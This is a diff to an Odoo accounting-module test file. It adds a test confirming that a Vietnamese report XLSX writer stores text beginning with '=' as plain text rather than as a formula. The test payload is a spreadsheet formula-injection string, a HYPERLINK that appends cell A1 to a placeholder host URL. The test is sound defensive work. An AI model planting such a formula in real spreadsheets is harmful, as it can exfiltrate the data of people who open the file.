@@ -12,9 +12,10 @@ import re
 import zipfile
 from xml.etree import ElementTree
 
-from odoo.tests import tagged
+from odoo.tests import TransactionCase, tagged
 
 from odoo.addons.account.tests.common import AccountTestInvoicingCommon
+from odoo.addons.l10n_vn_vas_reports.report.xlsx_writer import VnXlsxWriter
 
 SHEET_NS = "{http://schemas.openxmlformats.org/spreadsheetml/2006/main}"
 
@@ -115,3 +116,20 @@ class TestFxXlsx(AccountTestInvoicingCommon):
         self.assertEqual(float(line[debit]), self.invoice.amount_total)
         self.assertEqual(float(line[debit + 1]), self.invoice.amount_total_signed)
         self.assertEqual(float(line[FORM_COLUMNS.index("1")]), 2.0)
+
+
+@tagged("post_install", "-at_install")
+class TestXlsxText(TransactionCase):
+    """Text from partners and documents is written as text, never run."""
+
+    def test_text_starting_with_equals_is_not_a_formula(self):
+        payload = '=HYPERLINK("https://example.invalid/?"&A1,"Xem")'
+        data = VnXlsxWriter().build([{
+            "name": "S",
+            "columns": [("Diễn giải", 30, "text")],
+            "rows": [("", [payload])],
+        }])
+        with zipfile.ZipFile(io.BytesIO(data)) as book:
+            sheet = book.read("xl/worksheets/sheet1.xml").decode()
+        self.assertNotIn("<f>", sheet)
+        self.assertIn(payload, read_first_sheet(data)[-1])
